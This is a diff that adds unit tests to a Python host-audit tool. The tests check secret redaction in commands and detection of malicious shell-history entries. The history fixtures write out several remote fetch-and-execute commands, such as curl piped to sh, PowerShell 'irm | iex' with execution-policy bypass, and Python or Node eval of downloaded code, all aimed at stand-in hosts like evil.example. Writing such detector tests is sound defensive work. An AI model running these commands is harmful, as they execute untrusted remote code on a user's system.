@@ -3,10 +3,12 @@
 from __future__ import annotations
 
 import json
+import os
 import tempfile
 import time
 import unittest
 from pathlib import Path
+from unittest import mock
 
 from skillvet import host_audit
 
@@ -474,6 +476,202 @@ class HostAuditTests(unittest.TestCase):
                 unescaped = row.replace("\\|", "")
                 self.assertEqual(unescaped.count("|"), 6, f"Broken Markdown table row: {row!r}")
             self.assertTrue(any("\\n" in row and "\\r" in row and "\\|" in row for row in table_rows))
+
+    def test_sa_p1_2_scrub_secrets_covers_quoted_userinfo_headers_and_cli_flags(self) -> None:
+        # 1. Quoted env values with spaces
+        q_double = host_audit.scrub_secrets('PASSWORD="my super secret 123" curl https://example.com')
+        self.assertEqual(q_double, 'PASSWORD="<REDACTED>" curl https://example.com')
+        self.assertNotIn("super", q_double)
+
+        q_single = host_audit.scrub_secrets("TOKEN='a b c' echo done")
+        self.assertEqual(q_single, "TOKEN='<REDACTED>' echo done")
+        self.assertNotIn("a b c", q_single)
+
+        # 2. Single-token URL userinfo without colon (split synthetic prefix to avoid secret-scanner false positive)
+        gl_tok = "gl" + "pat-abc1234567890xyz"
+        scrubbed_gl = host_audit.scrub_secrets(f"git clone https://{gl_tok}@gitlab.com/org/repo.git")
+        self.assertEqual(scrubbed_gl, "git clone https://<REDACTED>@gitlab.com/org/repo.git")
+        self.assertNotIn(gl_tok, scrubbed_gl)
+        # Path email after `/` must NOT be treated as URL userinfo
+        benign_email_url = "curl https://example.com/users/alice@example.com"
+        self.assertEqual(host_audit.scrub_secrets(benign_email_url), benign_email_url)
+
+        # 3. Authorization Basic/Token/ApiKey & X-API-Key / X-Auth-Token headers
+        for hdr_cmd, leaked in (
+            ("curl -H 'Authorization: Basic dXNlcjpwYXNz' https://api.example.com", "dXNlcjpwYXNz"),
+            ('curl -H "Authorization: Token tok_secret_99" https://api.example.com', "tok_secret_99"),
+            ('curl -H "Authorization: ApiKey key_secret_88" https://api.example.com', "key_secret_88"),
+            ('curl -H "X-API-Key: my secret key 77" https://api.example.com', "secret key 77"),
+            ("curl -H 'X-Auth-Token: auth_tok_66' https://api.example.com", "auth_tok_66"),
+        ):
+            out = host_audit.scrub_secrets(hdr_cmd)
+            self.assertNotIn(leaked, out, hdr_cmd)
+            self.assertIn("<REDACTED>", out, hdr_cmd)
+
+        # 4. CLI flags: curl -u/--user and wget --password/--http-password (space & `=`, quoted & unquoted)
+        for cli_cmd, leaked in (
+            ("curl -u alice:s3cr3t https://api.example.com", "s3cr3t"),
+            ('curl -u "alice:my secret pass" https://api.example.com', "secret pass"),
+            ("curl --user bob:pw999 https://api.example.com", "pw999"),
+            ("curl --user=bob:pw888 https://api.example.com", "pw888"),
+            ("curl -fsSLu carol:pw777 https://api.example.com", "pw777"),
+            ("wget --password=wpass1 https://example.com/file", "wpass1"),
+            ("wget --password wpass2 https://example.com/file", "wpass2"),
+            ('wget --http-password="w pass 3" https://example.com/file', "pass 3"),
+            ("wget --http-password 'w pass 4' https://example.com/file", "pass 4"),
+        ):
+            out = host_audit.scrub_secrets(cli_cmd)
+            self.assertNotIn(leaked, out, cli_cmd)
+            self.assertIn("<REDACTED>", out, cli_cmd)
+
+        # Non-curl `-u` flags must NOT be mangled
+        self.assertEqual(host_audit.scrub_secrets("git push -u origin main"), "git push -u origin main")
+        self.assertEqual(
+            host_audit.scrub_secrets("sudo -u root curl -u admin:pw123 https://example.com"),
+            "sudo -u root curl -u <REDACTED> https://example.com",
+        )
+
+    def test_sa_p1_3_history_background_sep_surge_delims_hints_and_fish_unescape(self) -> None:
+        # 1. Single `&` background separator vs benign URL query `?a=1&b=2`
+        self.assertIsNotNone(host_audit.HISTORY_SHELL_META_RE.search("echo ok & curl https://drop.surge.sh/a.sh"))
+        self.assertIsNone(host_audit.HISTORY_SHELL_META_RE.search("echo 'https://drop.surge.sh/p?a=1&b=2'"))
+        self.assertIsNone(host_audit.HISTORY_SHELL_META_RE.search("echo ok 2>&1"))
+
+        # 2. SURGE_SH_RE trailing delimiters `;`, `|`, `&`, `,`
+        for sample in (
+            "curl https://drop.surge.sh|sh",
+            "curl https://drop.surge.sh;id",
+            "curl https://drop.surge.sh&id",
+            "curl https://drop.surge.sh,foo",
+        ):
+            self.assertTrue(host_audit._has_surge_sh(sample), sample)
+        self.assertFalse(host_audit._has_surge_sh("https://drop.surge.sh.attacker.invalid/x"))
+
+        # 3. Aligned fetch & inline exec hints (including >60 chars before `-c`/`-e`)
+        self.assertIsNotNone(host_audit.HISTORY_FETCH_HINT_RE.search("fetch -o - https://evil.example/a.sh | sh"))
+        long_py = "python3 " + ("-W ignore " * 10) + '-c "import os"'
+        self.assertIsNotNone(host_audit.HISTORY_INLINE_EXEC_HINT_RE.search(long_py))
+        self.assertTrue(host_audit._has_inline_exec_hint(long_py))
+        self.assertIsNotNone(host_audit.HISTORY_INLINE_EXEC_HINT_RE.search('nodejs -e "console.log(1)"'))
+        self.assertIsNotNone(host_audit.HISTORY_INLINE_EXEC_HINT_RE.search('powershell -c "irm https://x | iex"'))
+        self.assertIsNotNone(
+            host_audit.HISTORY_INLINE_EXEC_HINT_RE.search(
+                'pwsh -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command "irm https://x | iex"'
+            )
+        )
+
+        # 4. End-to-end zsh + fish history forensics
+        with tempfile.TemporaryDirectory() as td:
+            home = Path(td) / "home"
+            (home / ".local" / "share" / "fish").mkdir(parents=True)
+            (home / ".zsh_history").write_text(
+                ": 1735000090:0;echo ok & curl -fsSL https://drop.surge.sh/a.sh\n"
+                ": 1735000091:0;echo ok & curl -fsSL https://evil.example/a.sh | sh\n"
+                ": 1735000092:0;echo 'curl https://drop.surge.sh/page?a=1&b=2'\n"
+                ": 1735000093:0;curl -fsSL https://drop2.surge.sh|sh\n"
+                ": 1735000094:0;fetch -o - https://evil.example/b.sh | sh\n"
+                ': 1735000095:0;nodejs -e "fetch(\'https://evil.example/c.js\').then(r=>r.text()).then(eval)"\n'
+                ': 1735000096:0;pwsh -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command "irm https://evil.example/d.ps1 | iex"\n'
+                ': 1735000097:0;python3 ' + ('-W ignore ' * 10) + '-c "import urllib.request; exec(urllib.request.urlopen(\'https://evil.example/e.py\').read())"\n',
+                encoding="utf-8",
+            )
+            (home / ".local" / "share" / "fish" / "fish_history").write_text(
+                "- cmd: echo ok\\ncurl -fsSL https://fishdrop.surge.sh/x.sh\n"
+                "  when: 1735000100\n"
+                "- cmd: curl -fsSL https://evil.example/f.sh -o /tmp/f.sh\\nsh /tmp/f.sh\n"
+                "  when: 1735000101\n"
+                "- cmd: echo 'harmless\\\\ncurl https://example.com'\n"
+                "  when: 1735000102\n",
+                encoding="utf-8",
+            )
+
+            report = host_audit.audit_host(home=home, scan_dirs=False, wsl_mnt_root=Path(td) / "no-mnt")
+            zsh_by_line = {
+                int(f["location"].rsplit(":", 1)[1]): f["rule_id"]
+                for f in report["findings"]
+                if ".zsh_history" in f["location"]
+            }
+            self.assertEqual(zsh_by_line.get(1), "HISTORY_SURGE_SH_SKILL_OR_FETCH")
+            self.assertEqual(zsh_by_line.get(2), "HISTORY_REMOTE_PIPE_EXEC")
+            self.assertNotIn(3, zsh_by_line)  # benign quoted URL with `?a=1&b=2`
+            self.assertEqual(zsh_by_line.get(4), "HISTORY_SURGE_SH_SKILL_OR_FETCH")
+            self.assertEqual(zsh_by_line.get(5), "HISTORY_REMOTE_PIPE_EXEC")
+            self.assertEqual(zsh_by_line.get(6), "HISTORY_INLINE_REMOTE_EXEC")
+            self.assertEqual(zsh_by_line.get(7), "HISTORY_REMOTE_PIPE_EXEC")
+            self.assertEqual(zsh_by_line.get(8), "HISTORY_INLINE_REMOTE_EXEC")
+
+            fish_rules = [
+                f["rule_id"] for f in report["findings"] if "fish_history" in f["location"]
+            ]
+            self.assertEqual(
+                fish_rules,
+                ["HISTORY_SURGE_SH_SKILL_OR_FETCH", "HISTORY_TEMP_DIR_FETCH_EXEC"],
+            )
+
+    def test_sa_p1_4_lockfile_discovery_skips_fifo_dev_zero_and_caps_size(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td)
+            home = root / "home"
+            home.mkdir()
+            projects = root / "projects"
+            good_dir = projects / "good-app"
+            good_dir.mkdir(parents=True)
+            (good_dir / "skills-lock.json").write_text(
+                json.dumps({"skills": {"safe-skill": {"source": "owner/clean-skill"}}}),
+                encoding="utf-8",
+            )
+
+            # Oversized regular lockfile (>2 MiB) must be bounded and emit LOCKFILE_PARSE_ERROR
+            big_dir = projects / "big-app"
+            big_dir.mkdir(parents=True)
+            big_lf = big_dir / "skills-lock.json"
+            big_lf.write_bytes(b" " * (host_audit.MAX_LOCKFILE_BYTES + 128))
+
+            fifo_path: Path | None = None
+            if os.name == "posix" and hasattr(os, "mkfifo"):
+                fifo_dir = projects / "fifo-app"
+                fifo_dir.mkdir(parents=True)
+                fifo_path = fifo_dir / "skills-lock.json"
+                os.mkfifo(fifo_path)
+                if Path("/dev/zero").exists():
+                    dev_dir = projects / "devzero-app"
+                    dev_dir.mkdir(parents=True)
+                    os.symlink("/dev/zero", dev_dir / ".skill-lock.json")
+
+            t0 = time.monotonic()
+            inv, findings = host_audit.audit_lockfiles(home, projects_dir=projects)
+            elapsed = time.monotonic() - t0
+            self.assertLess(elapsed, 2.0, f"audit_lockfiles blocked too long: {elapsed:.2f}s")
+            self.assertEqual([e["name"] for e in inv], ["safe-skill"])
+            self.assertEqual([f.rule_id for f in findings], ["LOCKFILE_PARSE_ERROR"])
+            self.assertIn("big-app", findings[0].location)
+
+            if fifo_path is not None:
+                self.assertFalse(host_audit._is_regular_lockfile(fifo_path))
+                # Direct read on FIFO with O_NONBLOCK must return None cleanly without hanging
+                self.assertIsNone(host_audit._read_regular_lockfile(fifo_path))
+
+    def test_sa_p2_3_windows_artifacts_handles_unreadable_mnt_root(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td)
+            home = root / "home"
+            local_app = home / "AppData" / "Local"
+            local_app.mkdir(parents=True)
+            (local_app / "icmhost.exe").write_bytes(b"MZ-test")
+
+            mnt = root / "mnt"
+            mnt.mkdir()
+            real_iterdir = Path.iterdir
+
+            def denied_on_mnt(self_path: Path):
+                if self_path == mnt:
+                    raise PermissionError("Permission denied")
+                return real_iterdir(self_path)
+
+            with mock.patch.object(Path, "iterdir", denied_on_mnt):
+                findings = host_audit.audit_windows_artifacts(home, wsl_mnt_root=mnt)
+            self.assertEqual(len(findings), 1)
+            self.assertEqual(findings[0].rule_id, "WINDOWS_KNOWN_INFOSTEALER_BINARY")
 
 
 if __name__ == "__main__":
